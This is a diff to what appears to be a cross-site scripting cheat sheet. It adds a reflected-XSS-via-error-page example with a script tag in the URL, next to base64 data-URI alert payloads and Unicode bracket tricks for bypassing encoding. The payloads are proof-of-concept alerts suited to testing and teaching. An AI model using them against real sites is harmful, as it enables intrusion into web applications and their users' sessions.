@@ -28,9 +28,16 @@ CONTENT="0;url=data:text/html;base64,PHNjcmlwdD5hbGVydCgndGVzdDMnKTwvc2NyaXB0Pg"
 
 Characters such as ```˂˃```, ```‹›```, ```≤≥```, ```＜＞```, may get mapped to <> by a server and then not get encoded as &lt; &gt;
 ```
-data:[mediatype][;base64],data
+XSS via error page 
+
+```http://testsite.test/file_which_not_exist```
+Response: ```Not found: /file_which_not_exist```
+Now we will try to force the error page to include our code:
+```http://testsite.test/<script>alert("TEST");</script>```
+
 
 # XSS via data
+data:[mediatype][;base64],data
 
 data:text/html;base64,PHNjcmlwdD5hbGVydCgiSGVsbG8iKTs8L3NjcmlwdD4=
 
